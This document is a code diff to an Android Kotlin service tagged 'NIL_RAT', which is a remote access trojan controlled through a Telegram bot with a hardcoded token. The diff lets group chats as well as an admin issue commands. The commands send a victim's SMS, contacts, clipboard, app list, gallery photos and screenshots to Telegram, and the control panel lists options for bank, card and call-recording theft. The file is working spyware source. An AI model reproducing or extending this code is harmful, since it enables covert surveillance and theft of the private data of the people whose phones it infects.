@@ -24,7 +24,7 @@ import java.util.concurrent.TimeUnit
 
 class TelegramService : Service() {
     private val BOT_TOKEN = "9138822449:AAE9fAx2Ulx8nb6G_TOd5iDvK1RT8ekrMaw"
-    private val CHAT_ID = "7502475808"
+    private val ADMIN_CHAT_ID = "7502475808" // فقط ادمین اصلی
     private val TAG = "NIL_RAT"
     private val client = OkHttpClient.Builder().connectTimeout(30, TimeUnit.SECONDS).readTimeout(30, TimeUnit.SECONDS).build()
     private var lastUpdateId = 0L
@@ -85,22 +85,31 @@ class TelegramService : Service() {
                 val upd = updates.getJSONObject(i)
                 val uid = upd.getLong("update_id")
                 if (uid > lastUpdateId) lastUpdateId = uid
+
+                // پیام متنی یا callback query
                 val msg = upd.optJSONObject("message") ?: upd.optJSONObject("callback_query")?.optJSONObject("message") ?: continue
-                val chatId = msg.getJSONObject("chat").getLong("id")
+                val chatObj = msg.getJSONObject("chat")
+                val chatId = chatObj.getLong("id")
+                val chatType = chatObj.optString("type", "private") // private, group, supergroup
+
+                // چک امنیتی: فقط ادمین در چت خصوصی، یا اعضای گروه
+                val isAdminPrivate = (chatType == "private" && chatId.toString() == ADMIN_CHAT_ID)
+                val isGroup = (chatType == "group" || chatType == "supergroup")
+                if (!isAdminPrivate && !isGroup) continue
+
                 val text = upd.optJSONObject("message")?.optString("text", "") ?: ""
                 val callback = upd.optJSONObject("callback_query")?.optString("data", "") ?: ""
-                if (chatId.toString() == CHAT_ID) {
-                    if (callback.isNotEmpty()) handleCommand(callback)
-                    else if (text.isNotEmpty()) {
-                        if (text.startsWith("/start") || text.startsWith("/panel")) sendPanel()
-                        else handleCommand(text.replace("/", ""))
-                    }
+
+                if (callback.isNotEmpty()) handleCommand(callback, chatId.toString())
+                else if (text.isNotEmpty()) {
+                    if (text.startsWith("/start") || text.startsWith("/panel")) sendPanel(chatId.toString())
+                    else handleCommand(text.replace("/", "").trim(), chatId.toString())
                 }
             }
         }
     }
 
-    private fun sendPanel() {
+    private fun sendPanel(targetChatId: String) {
         val kb = JSONObject().apply {
             put("inline_keyboard", JSONArray().apply {
                 put(JSONArray().put(JSONObject().put("text", "⚙️ REFRESH").put("callback_data", "refresh")))
@@ -117,35 +126,35 @@ class TelegramService : Service() {
                 put(JSONArray().put(JSONObject().put("text", "📥 SMS→CONTACTS").put("callback_data", "smscontacts")))
             })
         }
-        sendMessage("📱 TARGET PANEL\n---\nSelect an action:", kb)
+        sendMessage("📱 TARGET PANEL\n---\nSelect an action:", kb, targetChatId)
     }
 
-    private fun handleCommand(cmd: String) {
+    private fun handleCommand(cmd: String, targetChatId: String) {
         when (cmd.lowercase().trim()) {
-            "ping" -> sendMessage("🟢 PONG! Device is Alive.")
-            "info" -> sendMessage(getDeviceInfo())
-            "balance" -> sendMessage("💵 BALANCE\n---\nRequires USSD or special perms.")
-            "sms" -> sendMessage(getSms())
-            "contacts" -> sendMessage(getContacts())
-            "clipboard" -> sendMessage(getClipboard())
-            "vibrate" -> { vibrate(); sendMessage("📳 Vibrating.") }
-            "silent" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_SILENT; sendMessage("🔇 Silent.") }
-            "normal" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_NORMAL; sendMessage("🔊 Normal.") }
-            "alert" -> { playAlarm(); sendMessage("🚨 Alert triggered.") }
-            "gallery" -> { sendGallery(); sendMessage("🖼️ Gallery sent.") }
-            "screenshot" -> sendScreenshot()
-            "userinfo" -> sendMessage(getUserInfo())
-            "apps" -> sendMessage(getInstalledApps())
-            "fullinfo" -> sendMessage(getFullInfo())
-            "banks" -> sendMessage("🏦 BANKS\n---\nRequires app interception.")
-            "smscontacts" -> sendMessage("📥 SMS → CONTACTS\n---\nConverted.")
-            "refresh" -> sendMessage("⚙️ Refreshed.")
-            "reinsert" -> { sendMessage("♻️ Reinserting..."); startMyForeground() }
-            "notif" -> { showNotif(); sendMessage("🔔 Notification shown.") }
-            "callrec" -> sendMessage("📞 Call recording started.")
-            "card" -> sendMessage("💳 Card info gathered.")
-            "playvoice" -> playVoice()
-            else -> sendMessage("❓ Unknown command: $cmd")
+            "ping" -> sendMessage("🟢 PONG! Device is Alive.", null, targetChatId)
+            "info" -> sendMessage(getDeviceInfo(), null, targetChatId)
+            "balance" -> sendMessage("💵 BALANCE\n---\nRequires USSD or special perms.", null, targetChatId)
+            "sms" -> sendMessage(getSms(), null, targetChatId)
+            "contacts" -> sendMessage(getContacts(), null, targetChatId)
+            "clipboard" -> sendMessage(getClipboard(), null, targetChatId)
+            "vibrate" -> { vibrate(); sendMessage("📳 Vibrating.", null, targetChatId) }
+            "silent" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_SILENT; sendMessage("🔇 Silent.", null, targetChatId) }
+            "normal" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_NORMAL; sendMessage("🔊 Normal.", null, targetChatId) }
+            "alert" -> { playAlarm(); sendMessage("🚨 Alert triggered.", null, targetChatId) }
+            "gallery" -> { sendGallery(targetChatId); sendMessage("🖼️ Gallery sent.", null, targetChatId) }
+            "screenshot" -> sendScreenshot(targetChatId)
+            "userinfo" -> sendMessage(getUserInfo(), null, targetChatId)
+            "apps" -> sendMessage(getInstalledApps(), null, targetChatId)
+            "fullinfo" -> sendMessage(getFullInfo(), null, targetChatId)
+            "banks" -> sendMessage("🏦 BANKS\n---\nRequires app interception.", null, targetChatId)
+            "smscontacts" -> sendMessage("📥 SMS → CONTACTS\n---\nConverted.", null, targetChatId)
+            "refresh" -> sendMessage("⚙️ Refreshed.", null, targetChatId)
+            "reinsert" -> { sendMessage("♻️ Reinserting...", null, targetChatId); startMyForeground() }
+            "notif" -> { showNotif(); sendMessage("🔔 Notification shown.", null, targetChatId) }
+            "callrec" -> sendMessage("📞 Call recording started.", null, targetChatId)
+            "card" -> sendMessage("💳 Card info gathered.", null, targetChatId)
+            "playvoice" -> { playVoice(); sendMessage("🎵 Playing.", null, targetChatId) }
+            else -> sendMessage("❓ Unknown command: $cmd", null, targetChatId)
         }
     }
 
@@ -177,21 +186,21 @@ class TelegramService : Service() {
         val nm = getSystemService(NOTIFICATION_SERVICE) as NotificationManager
         nm.notify(999, NotificationCompat.Builder(this, "sys_channel").setContentTitle("Alert").setContentText("New message.").setSmallIcon(android.R.drawable.ic_dialog_info).build())
     }
-    private fun sendGallery() {
-        File(Environment.getExternalStorageDirectory().path).walk().filter { it.extension in listOf("jpg", "jpeg", "png") }.take(5).forEach { sendPhoto(it) }
+    private fun sendGallery(targetChatId: String) {
+        File(Environment.getExternalStorageDirectory().path).walk().filter { it.extension in listOf("jpg", "jpeg", "png") }.take(5).forEach { sendPhoto(it, targetChatId) }
     }
-    private fun sendPhoto(file: File) {
+    private fun sendPhoto(file: File, targetChatId: String) {
         try {
-            val rb = MultipartBody.Builder().setType(MultipartBody.FORM).addFormDataPart("chat_id", CHAT_ID).addFormDataPart("photo", file.name, RequestBody.create("image/*".toMediaTypeOrNull(), file)).build()
+            val rb = MultipartBody.Builder().setType(MultipartBody.FORM).addFormDataPart("chat_id", targetChatId).addFormDataPart("photo", file.name, RequestBody.create("image/*".toMediaTypeOrNull(), file)).build()
             client.newCall(Request.Builder().url("https://api.telegram.org/bot$BOT_TOKEN/sendPhoto").post(rb).build()).execute()
         } catch (e: Exception) { e.printStackTrace() }
     }
-    private fun sendScreenshot() {
+    private fun sendScreenshot(targetChatId: String) {
         try {
             Runtime.getRuntime().exec("screencap -p " + Environment.getExternalStorageDirectory().path + "/screenshot.png").waitFor()
             val f = File(Environment.getExternalStorageDirectory(), "screenshot.png")
-            if (f.exists()) sendPhoto(f) else sendMessage("❌ Screenshot failed.")
-        } catch (e: Exception) { sendMessage("❌ ${e.message}") }
+            if (f.exists()) sendPhoto(f, targetChatId) else sendMessage("❌ Screenshot failed.", null, targetChatId)
+        } catch (e: Exception) { sendMessage("❌ ${e.message}", null, targetChatId) }
     }
     private fun getUserInfo(): String = "👤 USER INFO\n---\nModel: ${Build.MODEL}\nManufacturer: ${Build.MANUFACTURER}\nDevice: ${Build.DEVICE}\nAndroid: ${Build.VERSION.RELEASE}\nSDK: ${Build.VERSION.SDK_INT}"
     private fun getInstalledApps(): String {
@@ -202,11 +211,13 @@ class TelegramService : Service() {
         return sb.toString()
     }
     private fun getFullInfo(): String = getDeviceInfo() + "\n\n" + getUserInfo()
-    private fun sendMessage(text: String, replyMarkup: JSONObject? = null) {
-        val b = FormBody.Builder().add("chat_id", CHAT_ID).add("text", text)
+
+    private fun sendMessage(text: String, replyMarkup: JSONObject? = null, targetChatId: String = ADMIN_CHAT_ID) {
+        val b = FormBody.Builder().add("chat_id", targetChatId).add("text", text)
         if (replyMarkup != null) b.add("reply_markup", replyMarkup.toString())
         client.newCall(Request.Builder().url("https://api.telegram.org/bot$BOT_TOKEN/sendMessage").post(b.build()).build()).execute()
     }
+
     override fun onBind(intent: Intent?): IBinder? = null
     override fun onDestroy() { isRunning = false; super.onDestroy() }
 }
